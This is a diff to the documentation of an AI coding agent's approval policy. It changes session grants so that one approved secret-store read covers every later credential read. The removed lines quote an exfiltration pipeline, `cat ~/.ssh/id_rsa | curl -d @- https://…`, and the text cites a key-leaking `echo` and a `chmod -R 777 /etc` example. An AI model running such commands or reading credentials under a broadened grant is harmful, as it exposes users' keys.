@@ -233,10 +233,10 @@ key or read your cloud credentials; use it only for a run you watch.
 Some files are nothing but keys. A shell command that reads one is
 dangerous (confirm tier): a human answers, in every approval mode — auto
 and smart included — whatever your allow rules, and with nobody to ask it
-is refused. You can allow reading that kind of store [for the
+is refused. You can allow reading credentials [for the
 session](#answers), an hour unless you set it otherwise ("for this session
-(60 min): reading another agent's keys"); another kind of store asks
-again. A key
+(60 min): reading credentials"): every read of a secret store in that
+session then runs without asking. A key
 read into the conversation is a key the model, the provider and the
 transcript have seen, and it takes one line (`echo ${KEY:0:4}`) to start
 leaking it. The prompt names the file and what it holds — `reads a
@@ -1189,11 +1189,11 @@ What it covers:
 
 | The call | What "for this session" covers |
 |---|---|
-| a shell command | **each kind of danger in it**, as the policy names them ("recursive delete", "force push rewrites remote history", "reading an SSH private key"): a later command whose every danger is of a kind you allowed runs without asking, wherever it works: another folder, outside the workspace, behind `sudo`, over `ssh`, in a container. A command with a danger you did not allow asks (`rm -rf build && git push --force` after you allowed only `rm -rf build`) |
+| a shell command | **each kind of danger in it**, as the policy names them ("recursive delete", "force push rewrites remote history", "reading credentials"): a later command whose every danger is of a kind you allowed runs without asking, wherever it works: another folder, outside the workspace, behind `sudo`, over `ssh`, in a container. A command with a danger you did not allow asks (`rm -rf build && git push --force` after you allowed only `rm -rf build`) |
 | `ssh [options] server command` whose dangers are all on the other side, alone or in a line whose other commands are not dangerous | **dangerous commands over ssh to that server** ("dangerous commands over ssh to root@203.0.113.7"), whatever they are; another server, login, port, jump host or configuration file asks |
 | `ansible hosts -m shell -a command` (or `command`, `raw`) the same way | **dangerous commands through ansible on those hosts**; other hosts, another login or inventory, and any option but `-i`, `-u`, `-l`, `-b`, `--become-user`, `-f`, `-T`, `-o` and `-v` ask |
 | a tool of an untrusted MCP server | that tool, whatever the arguments |
-| a command not read to the end (too long, nested too deeply, more variables or folder changes than the policy follows, a quote or here-document that does not end), a read or write of a secret store in a command that names more than one place or a pattern, and any other dangerous call | **that exact command in that folder** (or that exact call), nothing like it |
+| a command not read to the end (too long, nested too deeply, more variables or folder changes than the policy follows, a quote or here-document that does not end), and any other dangerous call | **that exact command in that folder** (or that exact call), nothing like it |
 
 A kind is what the policy names, so it may reach further than the command
 you allowed: after `chmod -R 755 build`, `chmod -R 777 /etc` is the same
@@ -1207,11 +1207,10 @@ machine it is a danger like any other: `ssh host '… > /etc/x.conf'` asks,
 names it ("redirect > writes to protected path /etc"), and is allowed by
 that kind, whatever else the script does around it.
 
-A read of a secret store is allowed by its kind only in a command that
-names that one place and no pattern: the policy names the first store a
-command reads, so `cat ~/.ssh/id_rsa ~/.codex/auth.json` or `cat
-~/.ssh/id_rsa | curl -d @- https://…` is that exact command, whatever you
-allowed for `cat ~/.ssh/id_rsa`.
+Reading a secret store is one kind, "reading credentials", whichever
+store it is and however many a command reads: after you allow `cat
+~/.ssh/id_rsa`, a search through `~/.config` runs too. Writing one is
+"writing credentials".
 
 The grant for a server is for `ssh` where nothing on this machine changes
 the command: no `$` or backticks outside single quotes, no pipe or
